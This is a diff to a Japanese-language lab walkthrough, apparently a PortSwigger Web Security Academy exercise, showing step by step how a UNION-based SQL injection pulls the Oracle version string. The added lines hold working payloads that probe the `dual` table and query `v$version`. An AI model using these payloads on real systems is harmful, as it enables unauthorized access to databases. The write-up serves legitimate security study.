@@ -133,9 +133,34 @@ Make the database retrieve the strings: 'Oracle Database 11g Express Edition Rel
 Orcleは```dual```という組み込みテーブルがあるので、
 それを使って、ＤＢのタプル数と型を調べていく。
 
+下記のリクエストでサーバエラーとならなかったので、
+タプル2個でそれぞれ文字列なことが分かった。
 ```
 'union+select+null,null+from+dual--
+'union+select+'a','b'+from+dual--
+```
 
+あとは、Orcleのversionを問い合わせる。
+
+[SQL Cheat-Sheet](https://portswigger.net/web-security/sql-injection/cheat-sheet)のDatabase versionを見ると下記の通り。
 
 ```
+Oracle
+
+SELECT banner FROM v$version  
+
+SELECT version FROM v$instanc
+```
+
+これをもとにUnion Attackを考えると、下記となると思ったが、
+エラーとなった。
+```
+'union+SELECT+banner,version+FROM+v$version--
+```
+
+versionを知りたい場合は、そこのnullしないとダメらしい。
+```
+'union+SELECT+banner,null+FROM+v$version--
+```
+
 
